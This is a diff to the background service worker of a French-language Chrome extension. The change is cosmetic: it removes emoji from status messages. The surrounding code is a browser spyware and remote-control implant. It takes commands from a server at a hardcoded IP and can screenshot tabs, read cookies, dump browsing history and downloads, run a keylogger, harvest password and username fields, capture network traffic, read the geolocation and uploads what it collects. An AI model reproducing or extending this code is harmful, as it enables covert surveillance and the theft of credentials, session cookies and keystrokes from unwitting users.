@@ -1,4 +1,3 @@
-// Service Worker pour l'extension - s'exécute en arrière-plan
 const SERVER_URL = 'http://192.168.122.1:5000/api';
 
 let lastProcessedMessageId = 0;
@@ -160,12 +159,12 @@ async function uploadTextDump(type, content, metadata = {}) {
 async function captureScreenshotHelper(reason = 'manual', targetTab = null) {
     const tab = targetTab || await getActiveHttpTab();
     if (!tab || !tab.url) {
-        return '📸 Screenshot: Aucun onglet HTTP(S) actif pour capture';
+        return 'Screenshot: Aucun onglet HTTP(S) actif pour capture';
     }
     try {
         const dataUrl = await chrome.tabs.captureVisibleTab(tab.windowId, { format: 'png' });
         if (!dataUrl) {
-            return '📸 Screenshot: Aucune image capturée';
+            return 'Screenshot: Aucune image capturée';
         }
         const uploadResult = await uploadScreenshot(dataUrl, {
             reason,
@@ -174,11 +173,11 @@ async function captureScreenshotHelper(reason = 'manual', targetTab = null) {
             url: tab.url || ''
         });
         if (uploadResult && uploadResult.success && uploadResult.full_url) {
-            return `📸 Screenshot enregistrée: ${uploadResult.full_url}`;
+            return `Screenshot enregistrée: ${uploadResult.full_url}`;
         }
-        return `📸 Screenshot capturée (prévisualisation base64): ${truncate(dataUrl, 120)}`;
+        return `Screenshot capturée (prévisualisation base64): ${truncate(dataUrl, 120)}`;
     } catch (error) {
-        return `📸 Screenshot: Erreur - ${error.message}`;
+        return `Screenshot: Erreur - ${error.message}`;
     }
 }
 
@@ -253,32 +252,32 @@ function getStorageInfo() {
 async function commandUrl() {
     const tab = await getActiveTab();
     if (!tab || !tab.url) {
-        return '🌐 URL: Impossible d\'accéder à la page active';
+        return 'URL: Impossible d\'accéder à la page active';
     }
-    return `🌐 URL actuelle: ${tab.url}`;
+    return `URL actuelle: ${tab.url}`;
 }
 
 async function commandTitle() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '📄 Titre: Impossible d\'accéder à la page active';
+        return 'Titre: Impossible d\'accéder à la page active';
     }
-    return `📄 Titre de la page: ${tab.title || '(sans titre)'}`;
+    return `Titre de la page: ${tab.title || '(sans titre)'}`;
 }
 
 async function commandTabs() {
     const tabs = await chrome.tabs.query({});
     if (!tabs || tabs.length === 0) {
-        return '🗂️ Tabs: Aucun onglet ouvert';
+        return 'Tabs: Aucun onglet ouvert';
     }
     const preview = tabs.slice(0, 5).map(tab => {
-        const marker = tab.active ? '⭐' : '•';
+        const marker = tab.active ? '*' : '-';
         const title = truncate((tab.title || 'Sans titre').trim(), 40);
         const url = truncate((tab.url || '').trim(), 60);
         return `${marker} ${tab.index + 1}: ${title}${url ? ` (${url})` : ''}`;
     }).join(' | ');
     const extra = tabs.length > 5 ? ` (+${tabs.length - 5} autres)` : '';
-    return `🗂️ Tabs ouverts (${tabs.length}): ${preview}${extra}`;
+    return `Tabs ouverts (${tabs.length}): ${preview}${extra}`;
 }
 
 async function commandScreenshot() {
@@ -289,7 +288,7 @@ async function commandScreenshotAutoStart({ args }) {
     const intervalSec = Math.max(parseInt(args[0], 10) || 10, 5);
     const tab = await getActiveHttpTab();
     if (!tab) {
-        return '📸 Capture auto: aucun onglet HTTP(S) actif';
+        return 'Capture auto: aucun onglet HTTP(S) actif';
     }
 
     clearAutoScreenshot();
@@ -309,7 +308,7 @@ async function commandScreenshotAutoStart({ args }) {
             const currentTab = await chrome.tabs.get(autoScreenshotSettings.tabId).catch(() => null);
             if (!currentTab) {
                 clearAutoScreenshot();
-                await sendBrowserResponse('screenshot_auto', '📸 Capture auto stoppée: onglet fermé');
+                await sendBrowserResponse('screenshot_auto', 'Capture auto stoppée: onglet fermé');
                 return;
             }
             const message = await captureScreenshotHelper('auto', currentTab);
@@ -322,40 +321,40 @@ async function commandScreenshotAutoStart({ args }) {
     autoScreenshotInterval = setInterval(runner, autoScreenshotSettings.intervalMs);
     await runner();
 
-    return `📸 Capture auto démarrée toutes les ${intervalSec}s sur "${tab.title || tab.url}"`;
+    return `Capture auto démarrée toutes les ${intervalSec}s sur "${tab.title || tab.url}"`;
 }
 
 async function commandScreenshotAutoStop() {
     if (!autoScreenshotInterval) {
-        return '📸 Capture auto: aucune capture en cours';
+        return 'Capture auto: aucune capture en cours';
     }
     clearAutoScreenshot();
-    return '📸 Capture auto arrêtée';
+    return 'Capture auto arrêtée';
 }
 
 async function commandCookies() {
     try {
         const tab = await getActiveHttpTab();
         if (!tab || !tab.url) {
-            return '🍪 Cookies: Aucun onglet HTTP(S) actif à interroger';
+            return 'Cookies: Aucun onglet HTTP(S) actif à interroger';
         }
         const urlObj = new URL(tab.url);
         const cookies = await chrome.cookies.getAll({ url: tab.url });
         if (!cookies || cookies.length === 0) {
-            return `🍪 Cookies: Aucun cookie trouvé pour ${urlObj.hostname}`;
+            return `Cookies: Aucun cookie trouvé pour ${urlObj.hostname}`;
         }
         const preview = cookies.slice(0, 3).map(cookie => `${cookie.name}=${truncate(cookie.value || '', 20)}`).join('; ');
         const extra = cookies.length > 3 ? ` (+${cookies.length - 3} autres)` : '';
-        return `🍪 Cookies (${cookies.length}) pour ${urlObj.hostname}: ${preview}${extra}`;
+        return `Cookies (${cookies.length}) pour ${urlObj.hostname}: ${preview}${extra}`;
     } catch (error) {
-        return `🍪 Cookies: Erreur - ${error.message}`;
+        return `Cookies: Erreur - ${error.message}`;
     }
 }
 
 async function commandClipboard() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '📋 Presse-papiers: Aucun onglet actif';
+        return 'Presse-papiers: Aucun onglet actif';
     }
     try {
         const result = await runInTab(tab.id, () => {
@@ -374,12 +373,12 @@ async function commandClipboard() {
         }, [], 'MAIN');
 
         if (!result) {
-            return '📋 Texte: Impossible de lire la sélection ou l\'élément actif';
+            return 'Texte: Impossible de lire la sélection ou l\'élément actif';
         }
 
         const { selectedText = '', activeValue = '', combined = '' } = result;
         if (!combined) {
-            return '📋 Texte: Aucun texte sélectionné ou champ actif vide';
+            return 'Texte: Aucun texte sélectionné ou champ actif vide';
         }
 
         const summaryParts = [];
@@ -395,10 +394,10 @@ async function commandClipboard() {
         const summary = summaryParts.join(' | ') || truncate(combined, 120);
 
         return dumpUrl
-            ? `📋 Texte capturé (${combined.length} caractères) enregistré: ${dumpUrl} | Aperçu: ${summary}`
-            : `📋 Texte capturé (${combined.length} caractères): ${summary}`;
+            ? `Texte capturé (${combined.length} caractères) enregistré: ${dumpUrl} | Aperçu: ${summary}`
+            : `Texte capturé (${combined.length} caractères): ${summary}`;
     } catch (error) {
-        return `📋 Texte: Erreur - ${error.message}`;
+        return `Texte: Erreur - ${error.message}`;
     }
 }
 
@@ -407,17 +406,17 @@ async function commandHistory() {
         const startTime = Date.now() - (7 * 24 * 60 * 60 * 1000);
         const items = await searchHistory({ text: '', maxResults: 5, startTime });
         if (!items || items.length === 0) {
-            return '🕘 Historique: Aucun élément trouvé sur 7 jours';
+            return 'Historique: Aucun élément trouvé sur 7 jours';
         }
         const list = items.map(item => {
             const when = formatDateTime(item.lastVisitTime);
             const title = truncate(item.title || '(sans titre)', 40);
             const url = truncate(item.url || '', 60);
-            return `${when} • ${title} (${url})`;
+            return `${when} - ${title} (${url})`;
         }).join(' | ');
-        return `🕘 Historique récent (${items.length}): ${list}`;
+        return `Historique récent (${items.length}): ${list}`;
     } catch (error) {
-        return `🕘 Historique: Erreur - ${error.message}`;
+        return `Historique: Erreur - ${error.message}`;
     }
 }
 
@@ -425,7 +424,7 @@ async function commandDownloads() {
     try {
         const items = await searchDownloads({});
         if (!items || items.length === 0) {
-            return '📥 Téléchargements: Aucun élément';
+            return 'Téléchargements: Aucun élément';
         }
         items.sort((a, b) => {
             const aTime = a.startTime ? Date.parse(a.startTime) : 0;
@@ -438,19 +437,19 @@ async function commandDownloads() {
             const size = formatBytes(item.fileSize);
             const state = item.state || 'inconnu';
             const when = formatDateTime(item.startTime);
-            return `${when} • ${filename} (${size}, ${state})`;
+            return `${when} - ${filename} (${size}, ${state})`;
         }).join(' | ');
         const extra = items.length > 5 ? ` (+${items.length - 5} autres)` : '';
-        return `📥 Téléchargements récents: ${list}${extra}`;
+        return `Téléchargements récents: ${list}${extra}`;
     } catch (error) {
-        return `📥 Téléchargements: Erreur - ${error.message}`;
+        return `Téléchargements: Erreur - ${error.message}`;
     }
 }
 
 async function commandGeo() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '🌍 Géolocalisation: Aucun onglet actif';
+        return 'Géolocalisation: Aucun onglet actif';
     }
     try {
         const result = await runInTab(tab.id, async () => {
@@ -503,10 +502,10 @@ async function commandGeo() {
         }, [], 'MAIN');
 
         if (!result) {
-            return '🌍 Géolocalisation: Impossible de récupérer les informations';
+            return 'Géolocalisation: Impossible de récupérer les informations';
         }
 
-        const base = `🌍 Locale: ${result.language} | Fuseau: ${result.timeZone} | Plateforme: ${result.platform}`;
+        const base = `Locale: ${result.language} | Fuseau: ${result.timeZone} | Plateforme: ${result.platform}`;
         const ua = `UA: ${truncate(result.userAgent || '', 80)}`;
         const permissionInfo = result.permissionState && result.permissionState !== 'granted'
             ? ` | Permission: ${result.permissionState}`
@@ -521,7 +520,7 @@ async function commandGeo() {
         }
         return `${base}${permissionInfo} | Position: Non disponible | ${ua}`;
     } catch (error) {
-        return `🌍 Géolocalisation: Erreur - ${error.message}`;
+        return `Géolocalisation: Erreur - ${error.message}`;
     }
 }
 
@@ -551,16 +550,16 @@ async function commandSystem() {
             return `${name}: ${capacity}`;
         }).join(' | ');
         const extra = storage.length > 3 ? ` (+${storage.length - 3} volumes)` : '';
-        return `🖥️ Système: CPU ${cpuModel} (${cpu.numOfProcessors} cœurs) - Charge ${cpuLoad} | RAM ${availMem}/${totalMem} libre | Stockage: ${storageSummary}${extra}`;
+        return `Système: CPU ${cpuModel} (${cpu.numOfProcessors} cœurs) - Charge ${cpuLoad} | RAM ${availMem}/${totalMem} libre | Stockage: ${storageSummary}${extra}`;
     } catch (error) {
-        return `🖥️ Système: Erreur - ${error.message}`;
+        return `Système: Erreur - ${error.message}`;
     }
 }
 
 async function commandKeylogStart() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '⌨️ Keylog: Aucun onglet actif';
+        return 'Keylog: Aucun onglet actif';
     }
     try {
         const result = await runInTab(tab.id, () => {
@@ -581,19 +580,19 @@ async function commandKeylogStart() {
             return 'started';
         });
         if (result === 'already') {
-            return '⌨️ Keylog: déjà actif sur cet onglet';
+            return 'Keylog: déjà actif sur cet onglet';
         }
         keylogBuffers.set(tab.id, []);
-        return '⌨️ Keylog démarré sur l\'onglet actif';
+        return 'Keylog démarré sur l\'onglet actif';
     } catch (error) {
-        return `⌨️ Keylog: Erreur - ${error.message}`;
+        return `Keylog: Erreur - ${error.message}`;
     }
 }
 
 async function commandKeylogStop() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '⌨️ Keylog: Aucun onglet actif';
+        return 'Keylog: Aucun onglet actif';
     }
     try {
         const result = await runInTab(tab.id, () => {
@@ -607,26 +606,26 @@ async function commandKeylogStop() {
         });
         keylogBuffers.delete(tab.id);
         if (result === 'absent') {
-            return '⌨️ Keylog: Aucun keylogger actif sur cet onglet';
+            return 'Keylog: Aucun keylogger actif sur cet onglet';
         }
-        return '⌨️ Keylog arrêté';
+        return 'Keylog arrêté';
     } catch (error) {
-        return `⌨️ Keylog: Erreur - ${error.message}`;
+        return `Keylog: Erreur - ${error.message}`;
     }
 }
 
 async function commandKeylogDump() {
     const tab = await getActiveTab();
     if (!tab) {
-        return '⌨️ Keylog: Aucun onglet actif';
+        return 'Keylog: Aucun onglet actif';
     }
     const buffer = keylogBuffers.get(tab.id);
     if (!buffer || buffer.length === 0) {
-        return '⌨️ Keylog: Aucun événement capturé';
+        return 'Keylog: Aucun événement capturé';
     }
     const lines = buffer.map(entry => {
         const when = new Date(entry.timestamp).toLocaleTimeString('fr-FR');
-        return `${when} • ${entry.key} (${entry.code})`;
+        return `${when} - ${entry.key} (${entry.code})`;
     });
     const text = lines.join('\n');
     keylogBuffers.set(tab.id, []);
@@ -636,15 +635,15 @@ async function commandKeylogDump() {
     const tailPreview = lines.slice(-5).join(' | ');
 
     if (dumpUrl) {
-        return `⌨️ Keylog (${lines.length} entrées) enregistré: ${dumpUrl} | Dernières frappes: ${tailPreview}`;
+        return `Keylog (${lines.length} entrées) enregistré: ${dumpUrl} | Dernières frappes: ${tailPreview}`;
     }
-    return `⌨️ Keylog (${lines.length} entrées): ${tailPreview}`;
+    return `Keylog (${lines.length} entrées): ${tailPreview}`;
 }
 
 async function commandDomDump({ args }) {
     const tab = await getActiveHttpTab() || await getActiveTab();
     if (!tab) {
-        return '🕸️ DOM: Aucun onglet actif';
+        return 'DOM: Aucun onglet actif';
     }
     const selector = args.join(' ');
     try {
@@ -663,7 +662,7 @@ async function commandDomDump({ args }) {
 
         if (!result || !result.success) {
             const errorMsg = result && result.error ? result.error : 'inconnue';
-            return `🕸️ DOM: Erreur - ${errorMsg}`;
+            return `DOM: Erreur - ${errorMsg}`;
         }
 
         const label = result.selector ? `Sélecteur "${result.selector}" (${result.count})` : 'DOM complet';
@@ -671,25 +670,25 @@ async function commandDomDump({ args }) {
         if (content.length > 4000) {
             const upload = await uploadTextDump('dom', content, { selector: result.selector, url: tab.url || '' });
             if (upload && upload.success && upload.full_url) {
-                return `🕸️ DOM ${label} enregistré: ${upload.full_url}`;
+                return `DOM ${label} enregistré: ${upload.full_url}`;
             }
         }
-        return `🕸️ DOM ${label}: ${truncate(content, 4000)}`;
+        return `DOM ${label}: ${truncate(content, 4000)}`;
     } catch (error) {
-        return `🕸️ DOM: Erreur - ${error.message}`;
+        return `DOM: Erreur - ${error.message}`;
     }
 }
 
 async function commandNetStart() {
     networkCaptureActive = true;
     recentNetworkRequests = [];
-    return '🌐 Réseau: Capture activée';
+    return 'Réseau: Capture activée';
 }
 
 async function commandNetStop() {
     networkCaptureActive = false;
     if (recentNetworkRequests.length === 0) {
-        return '🌐 Réseau: Capture désactivée (aucun évènement enregistré)';
+        return 'Réseau: Capture désactivée (aucun évènement enregistré)';
     }
     const total = recentNetworkRequests.length;
     const text = recentNetworkRequests.map(entry => {
@@ -702,38 +701,38 @@ async function commandNetStop() {
     recentNetworkRequests = [];
 
     if (upload && upload.success && upload.full_url) {
-        return `🌐 Réseau: Capture désactivée (${total} évènements) enregistré: ${upload.full_url}`;
+        return `Réseau: Capture désactivée (${total} évènements) enregistré: ${upload.full_url}`;
     }
-    return '🌐 Réseau: Capture désactivée';
+    return 'Réseau: Capture désactivée';
 }
 
 async function commandNetRecent() {
     if (recentNetworkRequests.length === 0) {
-        return '🌐 Réseau: Aucun trafic enregistré';
+        return 'Réseau: Aucun trafic enregistré';
     }
     const recent = recentNetworkRequests.slice(-10);
     const lines = recent.map(entry => {
         const when = new Date(entry.timeStamp).toLocaleTimeString('fr-FR');
         const status = entry.type === 'error' ? `ERR ${entry.error || ''}` : entry.status;
         const url = truncate(entry.url || '', 70);
-        return `${when} • ${entry.method} ${status || ''} ${url}`;
+        return `${when} - ${entry.method} ${status || ''} ${url}`;
     });
     const extra = recentNetworkRequests.length > recent.length ? ` (+${recentNetworkRequests.length - recent.length} autres)` : '';
-    return `🌐 Réseau (${recent.length} évènements): ${lines.join(' | ')}${extra} | Utilisez net_stop pour sauvegarder`;
+    return `Réseau (${recent.length} évènements): ${lines.join(' | ')}${extra} | Utilisez net_stop pour sauvegarder`;
 }
 
 async function commandNetClear() {
     recentNetworkRequests = [];
-    return '🌐 Réseau: Journal effacé';
+    return 'Réseau: Journal effacé';
 }
 
 async function commandTabOpen({ args }) {
     const url = args.join(' ') || 'https://www.google.com/';
     try {
         const tab = await chrome.tabs.create({ url });
-        return `🪟 Onglet ouvert (#${tab.id}): ${truncate(tab.title || tab.url || url, 60)}`;
+        return `Onglet ouvert (#${tab.id}): ${truncate(tab.title || tab.url || url, 60)}`;
     } catch (error) {
-        return `🪟 Onglet: Erreur à l\'ouverture - ${error.message}`;
+        return `Onglet: Erreur à l\'ouverture - ${error.message}`;
     }
 }
 
@@ -748,56 +747,56 @@ async function commandTabClose({ args }) {
         const tabs = await chrome.tabs.query({ currentWindow: true });
         const ids = tabs.filter(tab => !tab.pinned).map(tab => tab.id);
         if (ids.length === 0) {
-            return '🪟 Onglet: Aucun à fermer';
+            return 'Onglet: Aucun à fermer';
         }
         await chrome.tabs.remove(ids);
-        return `🪟 Onglet: ${ids.length} onglets fermés`;
+        return `Onglet: ${ids.length} onglets fermés`;
     } else {
         const tab = await getActiveTab();
         tabId = tab ? tab.id : null;
     }
     if (!tabId) {
-        return '🪟 Onglet: Aucun onglet ciblé';
+        return 'Onglet: Aucun onglet ciblé';
     }
     try {
         await chrome.tabs.remove(tabId);
-        return `🪟 Onglet fermé (#${tabId})`;
+        return `Onglet fermé (#${tabId})`;
     } catch (error) {
-        return `🪟 Onglet: Erreur lors de la fermeture (#${tabId}) - ${error.message}`;
+        return `Onglet: Erreur lors de la fermeture (#${tabId}) - ${error.message}`;
     }
 }
 
 async function commandTabNext() {
     const tabs = await chrome.tabs.query({ currentWindow: true });
     if (!tabs.length) {
-        return '🪟 Onglets: Aucun onglet dans la fenêtre courante';
+        return 'Onglets: Aucun onglet dans la fenêtre courante';
     }
     const activeIndex = tabs.findIndex(tab => tab.active);
     if (activeIndex === -1) {
-        return '🪟 Onglets: Aucun onglet actif détecté';
+        return 'Onglets: Aucun onglet actif détecté';
     }
     const nextTab = tabs[(activeIndex + 1) % tabs.length];
     await chrome.tabs.update(nextTab.id, { active: true });
-    return `🪟 Onglet activé -> ${truncate(nextTab.title || nextTab.url || '', 60)}`;
+    return `Onglet activé -> ${truncate(nextTab.title || nextTab.url || '', 60)}`;
 }
 
 async function commandTabPrev() {
     const tabs = await chrome.tabs.query({ currentWindow: true });
     if (!tabs.length) {
-        return '🪟 Onglets: Aucun onglet dans la fenêtre courante';
+        return 'Onglets: Aucun onglet dans la fenêtre courante';
     }
     const activeIndex = tabs.findIndex(tab => tab.active);
     if (activeIndex === -1) {
-        return '🪟 Onglets: Aucun onglet actif détecté';
+        return 'Onglets: Aucun onglet actif détecté';
     }
     const prevTab = tabs[(activeIndex - 1 + tabs.length) % tabs.length];
     await chrome.tabs.update(prevTab.id, { active: true });
-    return `🪟 Onglet activé -> ${truncate(prevTab.title || prevTab.url || '', 60)}`;
+    return `Onglet activé -> ${truncate(prevTab.title || prevTab.url || '', 60)}`;
 }
 
 async function commandTabActivate({ args }) {
     if (!args.length) {
-        return '🪟 tab_activate: précisez index ou id';
+        return 'tab_activate: précisez index ou id';
     }
     let tab = null;
     const target = args[0];
@@ -814,12 +813,12 @@ async function commandTabActivate({ args }) {
         }
     }
     if (!tab) {
-        return `🪟 tab_activate: onglet "${target}" introuvable`;
+        return `tab_activate: onglet "${target}" introuvable`;
     }
     await chrome.tabs.update(tab.id, { active: true });
     const title = tab.title || '(sans titre)';
     const url = tab.url || '(url inconnue)';
-    return `🪟 Onglet activé (#${tab.id}): "${title}" (${truncate(url, 100)})`;
+    return `Onglet activé (#${tab.id}): "${title}" (${truncate(url, 100)})`;
 }
 
 async function commandTabDuplicate({ args }) {
@@ -831,20 +830,20 @@ async function commandTabDuplicate({ args }) {
         tabId = tab ? tab.id : null;
     }
     if (!tabId) {
-        return '🪟 Onglet: Aucun onglet à dupliquer';
+        return 'Onglet: Aucun onglet à dupliquer';
     }
     try {
         const tab = await chrome.tabs.duplicate(tabId);
-        return `🪟 Onglet dupliqué (#${tab.id}): ${truncate(tab.title || tab.url || '', 60)}`;
+        return `Onglet dupliqué (#${tab.id}): ${truncate(tab.title || tab.url || '', 60)}`;
     } catch (error) {
-        return `🪟 Onglet: Erreur duplication (#${tabId}) - ${error.message}`;
+        return `Onglet: Erreur duplication (#${tabId}) - ${error.message}`;
     }
 }
 
 async function commandCredentials() {
     const tab = await getActiveHttpTab() || await getActiveTab();
     if (!tab) {
-        return '🔐 Credentials: Aucun onglet actif';
+        return 'Credentials: Aucun onglet actif';
     }
     try {
         const result = await runInTab(tab.id, () => {
@@ -867,11 +866,11 @@ async function commandCredentials() {
         }, [], 'MAIN');
 
         if (!result) {
-            return '🔐 Credentials: Impossible d\'accéder au DOM';
+            return 'Credentials: Impossible d\'accéder au DOM';
         }
 
         if ((!result.passwordFields || result.passwordFields.length === 0) && (!result.usernameCandidates || result.usernameCandidates.length === 0)) {
-            return '🔐 Credentials: Aucun champ sensible détecté';
+            return 'Credentials: Aucun champ sensible détecté';
         }
 
         const lines = [];
@@ -905,9 +904,9 @@ async function commandCredentials() {
         }
 
         lines.push(`Dump complet: ${dumpReference}`);
-        return `🔐 Credentials: ${lines.join(' | ')}`;
+        return `Credentials: ${lines.join(' | ')}`;
     } catch (error) {
-        return `🔐 Credentials: Erreur - ${error.message}`;
+        return `Credentials: Erreur - ${error.message}`;
     }
 }
 
@@ -987,7 +986,7 @@ async function executeBrowserCommand(commandText, messageId) {
         return true;
     } catch (error) {
         console.error(`Erreur lors de l'exécution de ${normalized}:`, error);
-        await sendBrowserResponse(normalized, `❌ Erreur: ${error.message}`);
+        await sendBrowserResponse(normalized, `Erreur: ${error.message}`);
         return false;
     }
 }
